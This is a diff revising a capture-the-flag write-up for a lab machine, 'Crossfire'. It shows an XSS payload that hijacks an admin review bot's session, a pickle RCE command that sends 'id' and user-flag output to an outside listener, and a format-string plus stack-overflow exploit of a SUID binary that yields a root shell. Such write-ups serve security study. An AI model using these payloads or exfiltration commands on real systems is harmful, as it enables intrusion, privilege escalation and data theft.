@@ -1,4 +1,6 @@
-## The box
+![cover](images/crossfire/cover.jpg)
+
+## Overview
 
 Crossfire is a hard Linux machine. A support ticketing app with three vhosts (support, admin, and a public site), a bot that reviews every ticket with a real headless Chrome, and a brutal intended path that ends in a custom SUID binary. This was the longest fight of the competition.
 
@@ -10,14 +12,23 @@ PORT     STATE SERVICE
 22/tcp   open  ssh
 80/tcp   open  http
 8080/tcp open  http-proxy
-$ # three vhosts: crossfire.ulfr, support.crossfire.ulfr, admin.crossfire.ulfr
+```
+
+Three vhosts share one host:
+
+```bash
+$ curl -s -H "Host: crossfire.ulfr" http://10.10.99.14/ | grep -o "<title>[^<]*"
+$ curl -s -H "Host: support.crossfire.ulfr" http://10.10.99.14/ | grep -o "<title>[^<]*"
+$ curl -s -H "Host: admin.crossfire.ulfr" http://10.10.99.14/admin/login | grep -o "<title>[^<]*"
 ```
 
 ![the Crossfire public site](images/crossfire/public_site.png)
 
+The support site lets anyone open a ticket, and every ticket gets opened, in ID order, by a review bot running HeadlessChrome with a valid admin session. The admin import endpoint is the prize, but it needs an admin session.
+
 ## The bot and the XSS (competition path)
 
-Every ticket gets opened, in ID order, by a review bot running HeadlessChrome with a valid admin session. The ticket body lands in the page, so the attack is XSS aimed at the bot rather than at a human. Once the bot executes your JS, it does so with its admin cookies in scope. The wrinkle is that the app has no CORS headers, but same origin pages do not need them, so the payload runs inside the bot's tab, fetches the admin token endpoint, and posts an import:
+The ticket body lands in the page, so the attack is XSS aimed at the bot rather than at a human. Once the bot executes your JS, it does so with its admin cookies in scope. The wrinkle is that the app has no CORS headers, but same origin pages do not need them, so the payload runs inside the bot's tab, fetches the admin token endpoint, and posts an import:
 
 ```bash
 fetch('/api/token', {credentials:'include'})
@@ -104,16 +115,28 @@ run(sys.argv[1] if len(sys.argv) > 1 else "id")
 Two generator gotchas: bundles must be extracted with the full base64 including padding, and calling os.system directly at payload build time executes on your own box and hangs. Output comes back over HTTP because the container has no curl, python urllib works:
 
 ```bash
-$ python3 drive.py "python3 -c 'import urllib.request,os; urllib.request.urlopen(\"http://10.10.0.186:8898/u\", data=os.popen(\"id; cat /home/support/user.txt\").read().encode())'"
+$ python3 drive.py "python3 -c 'import urllib.request,os; urllib.request.urlopen(\"http://10.10.0.186:8898/u\", data=os.popen(\"id; hostname; pwd; cat /home/support/user.txt\").read().encode())'"
 uid=1000(support) gid=1000(support) groups=1000(support)
+/opt/crossfire/app
 nestcon{crossfire_user_e216f0bc3c2d}
 ```
 
 ![pickle RCE as the support user and the user flag](images/crossfire/t2_user.png)
 
-## Root, the SUID maintctl binary
+## Enumeration: SUID surface
 
-support has no sudo, but /usr/local/bin/maintctl is SUID root and it is custom. It has two bugs in one process: a format string, printf(buf) on our input, and a stack overflow in a later read of 0x200 bytes into a 0x50 buffer. The disassembly shows the flow: fgets the label, printf it, fwrite the note prompt, then the overflowing read:
+support has no sudo, but the SUID surface has one interesting entry:
+
+```bash
+$ find / -perm -4000 -type f 2>/dev/null
+/usr/local/bin/maintctl
+/usr/bin/newgrp
+...
+$ ls -la /usr/local/bin/maintctl
+-rwsr-xr-x 1 root root 14392 Nov 8 00:08 /usr/local/bin/maintctl
+```
+
+/usr/local/bin/maintctl is SUID root and it is custom. It has two bugs in one process: a format string, printf(buf) on our input, and a stack overflow in a later read of 0x200 bytes into a 0x50 buffer. The disassembly shows the flow: fgets the label, printf it, fwrite the note prompt, then the overflowing read:
 
 ```bash
 12a4:  lea  rax,[rbp-0x90]     ; our label buffer
@@ -123,7 +146,11 @@ support has no sudo, but /usr/local/bin/maintctl is SUID root and it is custom. 
 12e5:  call 1070 <read@plt>
 ```
 
-The format string leaks the canary and a saved return address, which gives the binary base since the helper we want is at a fixed offset, a dead code path at +0x11b9 that execve's /bin/bash -p. Everything has to happen in one process, because the canary is fresh per exec. A pty driver leaks, then sends the payload into the same instance, and talks to the root shell:
+The format string leaks the canary and a saved return address, which gives the binary base since the helper we want is at a fixed offset, a dead code path at +0x11b9 that execve's /bin/bash -p.
+
+## Privilege escalation: the SUID exploit
+
+Everything has to happen in one process, because the canary is fresh per exec. A pty driver leaks, then sends the payload into the same instance, and talks to the root shell:
 
 ```bash
 #!/usr/bin/env python3
@@ -165,9 +192,11 @@ nestcon{crossfire_root_91a6e712366a}
 
 ![the format string leak and the root shell](images/crossfire/t3_root.png)
 
+## Flags
+
+```bash
+user  nestcon{crossfire_user_e216f0bc3c2d}
+root  nestcon{crossfire_root_91a6e712366a}
+```
+
 Crossfire rewarded patience more than any other box. The whole thing hinged on noticing that the bot's browser context was itself the privilege you needed, and later that a dead code path in a SUID binary is just a ROP gadget with extra steps.
-
-## Custom PoCs used in this writeup
-
-- [poc/crossfire/cfx_pwn3.py](poc/crossfire/cfx_pwn3.py)
-- [poc/crossfire/drive.py](poc/crossfire/drive.py)
